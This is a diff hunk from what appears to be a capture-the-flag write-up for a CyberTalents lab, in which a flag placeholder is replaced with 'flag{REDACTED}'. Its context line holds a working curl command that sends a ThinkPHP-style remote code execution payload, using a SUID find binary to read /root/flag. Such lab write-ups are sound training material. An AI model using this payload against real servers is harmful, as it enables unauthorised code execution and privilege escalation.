@@ -74,6 +74,6 @@ I leverage the custom SUID binary /home/max/find to target the protected root fl
 > curl -s -X POST "[http://cdcamol2z7oimz50gmdvww87a1v585l3n1jwfqz6o-web.cybertalentslabs.com/index.php?s=captcha](http://cdcamol2z7oimz50gmdvww87a1v585l3n1jwfqz6o-web.cybertalentslabs.com/index.php?s=captcha)" \ -d "_method=__construct&filter[]=system&method=get&server[REQUEST_METHOD]=%2Fhome%2Fmax%2ffind+%2Froot%2fflag+-exec+cat+%7B%7D+%5c%3b"
 
 Output:
-FLAG{??????????????????}
+flag{REDACTED}
 
 
